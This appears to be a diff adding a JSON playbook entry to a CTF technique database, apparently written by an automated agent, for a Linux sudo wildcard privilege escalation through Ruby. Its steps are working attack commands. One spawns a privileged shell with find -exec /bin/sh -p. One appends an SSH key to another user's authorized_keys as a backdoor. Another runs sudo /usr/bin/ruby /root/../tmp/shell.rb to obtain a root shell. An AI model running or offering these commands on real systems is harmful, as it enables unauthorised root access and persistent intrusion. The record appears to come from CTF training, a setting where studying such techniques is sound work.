@@ -1,0 +1,350 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "linux-sudo-wildcard-ruby-path-traversal",
+  "technique_id": "TECH-36542D484028ACC4",
+  "name": "sudo Wildcard Ruby Path Traversal",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "privilege_escalation",
+  "platform": "Linux CTF / sudo",
+  "difficulty": "easy",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "sudo",
+    "Ruby",
+    "Linux"
+  ],
+  "description": "A sudoers rule such as (root) NOPASSWD: /usr/bin/ruby /root/*.rb checks a wildcard path but Ruby resolves the actual file. Create /tmp/shell.rb with exec '/bin/bash' and run sudo /usr/bin/ruby /root/../tmp/shell.rb to execute Ruby code as root. Sudo matches the real UID, so an euid-only shell cannot use another user's rule.",
+  "concept": "Escape a /root/*.rb sudo wildcard with path traversal and get a root shell.",
+  "objective": "Escape a /root/*.rb sudo wildcard with path traversal and get a root shell.",
+  "prerequisites": [],
+  "indicators": [
+    "sudo -l shows (ALL) NOPASSWD: /usr/bin/ruby /root/*.rb",
+    "user is in the sudo group",
+    "/tmp is writable",
+    "an euid-only shell does not match the sudo rule"
+  ],
+  "flag_method": {
+    "method": "Read /root/root.txt from the root shell.",
+    "location": "/root/root.txt",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "sudo authorizes based on the real UID; an euid-only SUID shell may not match another user's rule.",
+    "Wildcard path checks can disagree with the interpreter's path resolution.",
+    "Ruby's exec replaces the interpreter with a shell, inheriting root.",
+    "Path traversal like /root/../tmp/shell.rb satisfies a /root/*.rb pattern while running outside /root."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on Airplane: after obtaining a real carlos SSH session, sudo /usr/bin/ruby /root/../tmp/shell.rb returned uid=0 and /root/root.txt.",
+    "evidence": "id showed uid=0(root); cat /root/root.txt returned the root flag.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T17:06:12.772253+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on Airplane: after obtaining a real carlos SSH session, sudo /usr/bin/ruby /root/../tmp/shell.rb returned uid=0 and /root/root.txt. id showed uid=0(root); cat /root/root.txt returned the root flag.",
+  "when": {
+    "signals": [
+      "sudo wildcard on an interpreter and path",
+      "interpreter executes a file argument",
+      "path traversal can resolve outside the intended directory"
+    ],
+    "services": [],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "real-user",
+      "order": 1,
+      "phase": "setup",
+      "title": "Get a real session for the sudo user",
+      "action": "Sudo checks the real UID, not just euid. If you only have an euid shell from a SUID binary, write an SSH public key to that user's authorized_keys, then log in to get a real session.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "find . -exec /bin/sh -p \\; -quit; echo 'ssh-ed25519 AAAA...' >> /home/USER/.ssh/authorized_keys",
+      "commands": [
+        {
+          "shell": "find . -exec /bin/sh -p \\; -quit; echo 'ssh-ed25519 AAAA...' >> /home/USER/.ssh/authorized_keys",
+          "description": "",
+          "expected": "A real SSH session as the sudo-rule user."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A real SSH session as the sudo-rule user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use su with the user's password or another real-UID session.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "payload",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Create the malicious Ruby script",
+      "action": "Write a Ruby file in /tmp that replaces the process with a shell.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "echo 'exec \"/bin/bash\"' > /tmp/shell.rb",
+      "commands": [
+        {
+          "shell": "echo 'exec \"/bin/bash\"' > /tmp/shell.rb",
+          "description": "",
+          "expected": "/tmp/shell.rb exists and is readable."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "/tmp/shell.rb exists and is readable.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a Ruby one-liner or a different writable directory.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "sudo",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Run the wildcard path traversal",
+      "action": "Invoke the allowed interpreter with a path that starts with /root/ but resolves to /tmp via ... Sudo matches the rule string; Ruby opens the resolved file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "sudo /usr/bin/ruby /root/../tmp/shell.rb",
+      "commands": [
+        {
+          "shell": "sudo /usr/bin/ruby /root/../tmp/shell.rb",
+          "description": "",
+          "expected": "A root shell; id shows uid=0."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A root shell; id shows uid=0.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try /root/../tmp/./shell.rb or a symlink inside /root if writable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "order": 4,
+      "phase": "verification",
+      "title": "Read the root flag",
+      "action": "From the root shell, read /root/root.txt.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cat /root/root.txt",
+      "commands": [
+        {
+          "shell": "cat /root/root.txt",
+          "description": "",
+          "expected": "The root flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The root flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Enumerate /root and /flag*.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "real-user",
+      "order": 1,
+      "phase": "setup",
+      "title": "Get a real session for the sudo user",
+      "action": "Sudo checks the real UID, not just euid. If you only have an euid shell from a SUID binary, write an SSH public key to that user's authorized_keys, then log in to get a real session.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "find . -exec /bin/sh -p \\; -quit; echo 'ssh-ed25519 AAAA...' >> /home/USER/.ssh/authorized_keys",
+      "commands": [
+        {
+          "shell": "find . -exec /bin/sh -p \\; -quit; echo 'ssh-ed25519 AAAA...' >> /home/USER/.ssh/authorized_keys",
+          "description": "",
+          "expected": "A real SSH session as the sudo-rule user."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A real SSH session as the sudo-rule user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use su with the user's password or another real-UID session.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "payload",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Create the malicious Ruby script",
+      "action": "Write a Ruby file in /tmp that replaces the process with a shell.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "echo 'exec \"/bin/bash\"' > /tmp/shell.rb",
+      "commands": [
+        {
+          "shell": "echo 'exec \"/bin/bash\"' > /tmp/shell.rb",
+          "description": "",
+          "expected": "/tmp/shell.rb exists and is readable."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "/tmp/shell.rb exists and is readable.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a Ruby one-liner or a different writable directory.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "sudo",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Run the wildcard path traversal",
+      "action": "Invoke the allowed interpreter with a path that starts with /root/ but resolves to /tmp via ... Sudo matches the rule string; Ruby opens the resolved file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "sudo /usr/bin/ruby /root/../tmp/shell.rb",
+      "commands": [
+        {
+          "shell": "sudo /usr/bin/ruby /root/../tmp/shell.rb",
+          "description": "",
+          "expected": "A root shell; id shows uid=0."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A root shell; id shows uid=0.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try /root/../tmp/./shell.rb or a symlink inside /root if writable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "order": 4,
+      "phase": "verification",
+      "title": "Read the root flag",
+      "action": "From the root shell, read /root/root.txt.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cat /root/root.txt",
+      "commands": [
+        {
+          "shell": "cat /root/root.txt",
+          "description": "",
+          "expected": "The root flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The root flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Enumerate /root and /flag*.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "sudo",
+    "ruby",
+    "ssh"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T17:06:12.772480+00:00",
+  "updated_at": "2026-12-02T17:06:12.794879+00:00"
+}
